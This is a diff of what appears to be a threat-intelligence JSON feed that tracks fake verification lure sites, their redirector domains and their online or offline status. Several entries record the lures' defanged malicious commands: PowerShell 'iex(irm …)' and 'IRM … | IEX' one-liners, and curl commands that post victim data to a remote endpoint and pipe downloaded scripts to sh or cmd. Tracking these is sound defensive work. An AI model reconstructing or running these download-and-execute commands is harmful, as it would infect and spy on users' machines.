    "url": "https://vodoo.cf/",
    "brand": null,
    "product": null,
@@ -323616,7 +323865,7 @@
    "hosts": [
     {
      "host": "vodoo.cf",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-19",
      "last_seen": "2026-10-20"
     }
@@ -326611,8 +326860,8 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=76b77c66-bd7c-46be-9717-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fwebperfology.com%2F&os=Mac%2015&lastVisitAt=2026-12-08T00%3A41%3A23.867Z&lastShellAt=2026-12-08T00%3A41%3A23.867Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=0582f959-38e5-4a59-8f15-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fwebperfology.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-08T00%3A23%3A27.647Z\"\" -d \"\"lastShellAt=2026-12-08T00%3A23%3A27.647Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
+    "curl -sL -d \"id=c32b4db6-a6d6-47d5-bc64-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fwebperfology.com%2F&os=Mac%2015&lastVisitAt=2026-12-21T06%3A45%3A44.562Z&lastShellAt=2026-12-21T06%3A45%3A44.562Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=d8611378-371e-4f1d-b2d5-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fwebperfology.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-21T06%3A42%3A44.777Z\"\" -d \"\"lastShellAt=2026-12-21T06%3A42%3A44.777Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
@@ -326621,7 +326870,8 @@
     "browse-gh-codes.beer",
     "codes-veri.beer",
     "browse-cloud.codes",
-    "img-codes-cloude.info"
+    "img-codes-cloude.info",
+    "browser.older-codes.beer"
    ]
   },
   {
@@ -327825,11 +328075,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-30",
-   "last_online": "2026-12-20",
-   "offline_since": "2026-12-21",
+   "last_online": "2026-12-21",
+   "offline_since": null,
    "url": "https://wescenergy.co.za/",
    "brand": null,
    "product": null,
@@ -327851,7 +328101,7 @@
    "hosts": [
     {
      "host": "wescenergy.co.za",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-30"
     }
@@ -328448,11 +328698,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-30",
-   "last_online": "2026-12-20",
-   "offline_since": "2026-12-21",
+   "last_online": "2026-12-21",
+   "offline_since": null,
    "url": "https://wheeldoctors.co.za/",
    "brand": null,
    "product": null,
@@ -328474,7 +328724,7 @@
    "hosts": [
     {
      "host": "wheeldoctors.co.za",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-30"
     }
@@ -330296,20 +330546,19 @@
     "iex(irm 'hxxps[:]//hagosuro[.]lc/02/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'})"
    ],
    "connects_to": [
-    "hagosuro.lc",
-    "gfisoda.biz"
+    "hagosuro.lc"
    ],
    "lure_from": [
     "interseq.at",
     "newhurodl.org",
     "nikogdatakonebilo.cc",
     "efreitorher.org",
+    "sjkol.cc",
     "ciganshina.org",
     "pakistanskimalchik.org",
     "yaebalciganovvjopu.org",
     "yaponovosh.org",
-    "japlukarmore.org",
-    "biboiboboorl.org"
+    "japlukarmore.org"
    ]
   },
   {
@@ -330910,6 +331159,7 @@
    "actor": null,
    "actor_link": null,
    "commands": [
+    "IRM hxxps[:]//gitlab[.]com/alexhall400/e77-886b-[id]/-/raw/main/a3d-a904-4286-a9c0-[id] | IEX",
     "IRM gitlab[.]com/dsy648ajd6ff/7f1bafa-a7c5-477b-a7e3-[id]/-/raw/main/58C-4dC67f645812 | IEX"
    ],
    "connects_to": [],
@@ -336648,18 +336898,17 @@
    "connects_to": [
     "xorados.com",
     "t-trustrest.com",
-    "trek-72.com",
     "lepafonso.bz",
+    "trek-72.com",
     "hagosuro.lc",
     "groverudder12.com",
+    "prediyama.icu",
     "t-trustresnew.com",
     "trustchecknes.com",
-    "prediyama.icu",
     "fauilinga.icu"
    ],
    "lure_from": [
-    "interseq.at",
-    "jscdncloude.beer"
+    "interseq.at"
    ]
   },
   {
@@ -338280,11 +338529,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-11-16",
    "last_seen": "2026-11-19",
    "last_online": "2026-12-21",
-   "offline_since": null,
+   "offline_since": "2026-12-21",
    "url": "https://yubyte.com/",
    "brand": null,
    "product": null,
@@ -338306,7 +338555,7 @@
    "hosts": [
     {
      "host": "yubyte.com",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-11-16",
      "last_seen": "2026-11-19"
     }
